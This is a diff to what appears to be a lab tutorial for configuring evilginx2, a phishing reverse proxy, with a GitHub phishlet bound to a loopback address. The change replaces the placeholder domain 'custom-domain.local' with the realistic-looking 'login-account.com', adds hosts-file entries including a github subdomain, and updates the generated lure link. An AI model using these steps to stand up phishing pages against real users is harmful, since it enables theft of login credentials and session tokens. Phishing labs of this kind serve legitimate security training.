@@ -57,7 +57,7 @@ sudo evilginx2 -developer
 Define the base domain and point the local listener to your loopback address (`127.0.0.1`):
 
 ```
-config domain custom-domain.local
+config domain login-account.com
 config ip 127.0.0.1
 
 ```
@@ -67,7 +67,7 @@ config ip 127.0.0.1
 Bind the target profile (`github`) to the configured domain and enable the profile:
 
 ```
-phishlet hostname github custom-domain.local
+phishlet hostname github login-account.com
 phishlet enable github
 
 ```
@@ -84,8 +84,10 @@ sudo nano /etc/hosts
 ```
 2. Add the following records:  
 ```
-127.0.0.1   custom-domain.local
-127.0.0.1   api.custom-domain.local  
+127.0.0.1   login-account.com
+127.0.0.1   api.login-account.com
+127.0.0.1   github.login-account.com
+
 ```
 3. Save (`Ctrl+O`, `Enter`) and exit (`Ctrl+X`).
 
@@ -105,7 +107,7 @@ lures get-url 0
 
 ```
 
-*Generated Target Link:* `https://custom-domain.local/auth/login?id=0`
+*Generated Target Link:* `https://login-account.com/auth/login?id=0`
 
 ### Step 2: Target User Authentication Flow
 
